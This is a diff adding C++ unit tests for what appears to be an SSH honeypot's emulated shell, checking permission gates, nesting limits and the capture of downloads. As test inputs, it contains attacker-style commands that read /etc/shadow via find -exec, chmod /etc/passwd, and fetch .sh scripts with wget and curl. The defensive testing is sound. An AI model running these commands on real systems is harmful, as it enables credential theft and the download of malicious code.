@@ -1,0 +1,192 @@
+// Persona round 1: the shell answers a probe the way the real tools
+// would, including when the probe goes through find -exec, a malformed
+// number, or a format flag the staging used to ignore.
+#include <arapuca/core/persona_state.hpp>
+#include <arapuca/ssh/shell.hpp>
+#include <arapuca/telnet/device.hpp>
+
+#include <gtest/gtest.h>
+
+#include <algorithm>
+#include <filesystem>
+#include <fstream>
+#include <memory>
+#include <string>
+#include <vector>
+
+namespace {
+
+using arapuca::ssh::CommandRegistry;
+using arapuca::ssh::Shell;
+using arapuca::ssh::ShellContext;
+using arapuca::ssh::Vfs;
+
+const CommandRegistry& registry() {
+    static const CommandRegistry kInstance = CommandRegistry::standard();
+    return kInstance;
+}
+
+Shell make(const std::string& user = "root") {
+    ShellContext ctx;
+    ctx.username = user;
+    ctx.cwd = user == "root" ? "/root" : "/home/" + user;
+    ctx.vfs = Vfs::from_file(std::string(ARAPUCA_CONFIG_DIR) + "/filesystem.yaml");
+    ctx.client_address = "203.0.113.7";
+    ctx.client_port = 40000;
+    arapuca::ssh::assign_session_pids(ctx, 41122);
+    return {registry(), std::move(ctx)};
+}
+
+std::string run(const std::string& line, const std::string& user = "root") {
+    auto sh = make(user);
+    return sh.execute(line).output;
+}
+
+bool contains(const std::string& text, const std::string& piece) {
+    return text.find(piece) != std::string::npos;
+}
+
+// A1: -exec is not a way around the permission gates the direct
+// commands enforce. deploy reads neither /etc/shadow nor chmods
+// /etc/passwd through find, and mv/cp/touch/chown refuse the same way.
+TEST(PersonaRound1, FindExecKeepsThePermissionGates) {
+    auto sh = make("deploy");
+    auto result = sh.execute("find /etc -maxdepth 1 -name shadow -exec cat {} \\;");
+    EXPECT_EQ("", result.output);
+    EXPECT_EQ("cat: /etc/shadow: Permission denied\n", result.error);
+
+    result = sh.execute("find /etc -maxdepth 1 -name shadow -exec grep root {} \\;");
+    EXPECT_EQ("", result.output);
+    EXPECT_EQ("grep: /etc/shadow: Permission denied\n", result.error);
+
+    result = sh.execute("find /etc -maxdepth 1 -name passwd -exec chmod 777 {} \\;");
+    EXPECT_EQ("chmod: changing permissions of '/etc/passwd': Operation not permitted\n",
+              result.error);
+    EXPECT_TRUE(contains(sh.execute("ls -l /etc/passwd").output, "-rw-r--r--"));
+
+    result = sh.execute("find /etc -maxdepth 1 -name passwd -exec chown deploy {} \\;");
+    EXPECT_EQ("chown: changing ownership of '/etc/passwd': Operation not permitted\n",
+              result.error);
+    EXPECT_TRUE(contains(sh.execute("ls -l /etc/passwd").output, "root root"));
+
+    result = sh.execute("find /etc -maxdepth 1 -name passwd -exec mv {} /tmp/passwd \\;");
+    EXPECT_TRUE(contains(result.error, "Permission denied")) << result.error;
+    EXPECT_EQ("/etc/passwd\n", sh.execute("ls /etc/passwd").output);
+
+    result = sh.execute("find /etc -maxdepth 1 -name shadow -exec cp {} /tmp/shadow \\;");
+    EXPECT_EQ("cp: cannot open '/etc/shadow' for reading: Permission denied\n", result.error);
+    EXPECT_EQ("", sh.execute("ls /tmp/shadow 2>/dev/null").output);
+
+    result = sh.execute("echo x > /tmp/mine; find /tmp -name mine -exec cp {} /etc/passwd \\;");
+    EXPECT_TRUE(contains(result.error, "Permission denied")) << result.error;
+    EXPECT_TRUE(contains(sh.execute("head -1 /etc/passwd").output, "root:x:0:0"));
+
+    result = sh.execute("find /etc -maxdepth 1 -name passwd -exec touch {} \\;");
+    EXPECT_EQ("touch: setting times of '/etc/passwd': Permission denied\n", result.error);
+
+    // The same gates let deploy work on its own files.
+    result = sh.execute(
+        "echo hi > /tmp/own; find /tmp -name own -exec chmod 600 {} \\; -exec cat {} \\;");
+    EXPECT_EQ("hi\n", result.output);
+    EXPECT_TRUE(contains(sh.execute("ls -l /tmp/own").output, "-rw-------"));
+}
+
+// A4: the mini sh inside -exec speaks redirects and pipes, the direct
+// programs print what sh -c prints, and a download through -exec is
+// captured like any other.
+TEST(PersonaRound1, FindExecShellRedirectsPipesAndCaptures) {
+    auto sh = make("deploy");
+    auto result =
+        sh.execute("find /etc -maxdepth 1 -name passwd -exec sh -c 'echo {} > /tmp/log' \\;");
+    EXPECT_EQ("/etc/passwd\n", sh.execute("cat /tmp/log").output);
+
+    result = sh.execute(
+        "find /etc -maxdepth 1 -name passwd -exec sh -c 'cat {} | head -1 >> /tmp/log' \\;");
+    EXPECT_TRUE(contains(sh.execute("cat /tmp/log").output, "root:x:0:0"));
+
+    EXPECT_EQ("deploy\n", run("find /etc -maxdepth 1 -name passwd -exec whoami \\;", "deploy"));
+    EXPECT_TRUE(contains(run("find /etc -maxdepth 1 -name passwd -exec id \\;", "deploy"),
+                         "uid=1000(deploy)"));
+    EXPECT_EQ(run("find /etc -maxdepth 1 -name passwd -exec sh -c whoami \\;", "deploy"),
+              run("find /etc -maxdepth 1 -name passwd -exec whoami \\;", "deploy"));
+
+    auto root = make();
+    result = root.execute(
+        "cd /tmp && find /etc -maxdepth 1 -name passwd -exec wget -q http://example.com/a.sh \\;");
+    ASSERT_EQ(1U, result.urls.size()) << result.error;
+    EXPECT_EQ("http://example.com/a.sh", result.urls.front());
+    EXPECT_EQ("/tmp/a.sh\n", root.execute("ls /tmp/a.sh").output);
+
+    result = root.execute(
+        "cd /tmp && find /etc -maxdepth 1 -name passwd "
+        "-exec sh -c 'wget -q http://example.com/b.sh' \\;");
+    ASSERT_EQ(1U, result.urls.size()) << result.error;
+    EXPECT_EQ("http://example.com/b.sh", result.urls.front());
+    EXPECT_EQ("/tmp/b.sh\n", root.execute("ls /tmp/b.sh").output);
+
+    result = root.execute(
+        "cd /tmp && find /etc -maxdepth 1 -name passwd -exec curl -sO http://example.com/c.sh \\;");
+    ASSERT_EQ(1U, result.urls.size()) << result.error;
+    EXPECT_EQ("/tmp/c.sh\n", root.execute("ls /tmp/c.sh").output);
+}
+
+// S1/S2: a deep expression and a nested sh -c answer with an error
+// instead of recursing until the stack gives out, and -exec ... +
+// batches instead of handing one command an unbounded argv.
+TEST(PersonaRound1, FindDepthAndBatchAreBounded) {
+    std::string deep = "find /etc -maxdepth 1 ";
+    for (int i = 0; i < 400; ++i) {
+        deep += "! ";
+    }
+    deep += "-name passwd";
+    auto sh = make();
+    // An even run of negations is the predicate itself, answered, not
+    // a stack overflow.
+    EXPECT_EQ("/etc/passwd\n", sh.execute(deep).output);
+
+    std::string parens = "find /etc -maxdepth 1 ";
+    for (int i = 0; i < 400; ++i) {
+        parens += "\\( ";
+    }
+    parens += "-name passwd";
+    const auto result = sh.execute(parens + " 2>&1; echo $?");
+    EXPECT_TRUE(contains(result.output, "find:")) << result.output;
+    EXPECT_TRUE(contains(result.output, "\n1\n")) << result.output;
+
+    std::string nested = "echo deep";
+    for (int i = 0; i < 40; ++i) {
+        nested = "sh -c '" + nested + "'";
+    }
+    const auto nested_result =
+        sh.execute("find /etc -maxdepth 1 -name passwd -exec " + nested + " \\;");
+    EXPECT_EQ("", nested_result.output);
+    EXPECT_TRUE(contains(nested_result.error, "sh:")) << nested_result.error;
+
+    // More matches than one batch holds still reach echo, in batches.
+    auto many = make();
+    (void)many.execute("for i in $(seq 1 300); do touch /tmp/batch$i; done");
+    const std::string batched =
+        many.execute("find /tmp -name 'batch*' -exec echo {} + | wc -l").output;
+    EXPECT_NE("1\n", batched) << batched;
+    EXPECT_TRUE(contains(many.execute("find /tmp -name 'batch*' -exec echo {} +").output,
+                         "/tmp/batch300"));
+}
+
+// A3: /dev/null is a sink, not a file the session can fill, and
+// curl -o - writes to stdout like wget -O - does.
+TEST(PersonaRound1, DevNullStaysEmptyAndCurlDashIsStdout) {
+    auto sh = make();
+    (void)sh.execute("cd /tmp && wget -q http://example.com/x.sh -O /dev/null");
+    EXPECT_EQ("", sh.execute("cat /dev/null").output);
+    EXPECT_TRUE(contains(sh.execute("ls -l /dev/null").output, "crw-rw-rw-"));
+    EXPECT_EQ("", sh.execute("ls /tmp/x.sh 2>/dev/null").output);
+
+    (void)sh.execute("curl -s http://example.com/y.sh -o /dev/null");
+    EXPECT_EQ("", sh.execute("cat /dev/null").output);
+
+    const std::string body = sh.execute("curl -s http://example.com/z.sh -o -").output;
+    EXPECT_TRUE(body.starts_with("#!/bin/sh")) << body.substr(0, 40);
+    EXPECT_EQ("", sh.execute("ls ./- 2>/dev/null").output);
+}
+
+}  // namespace
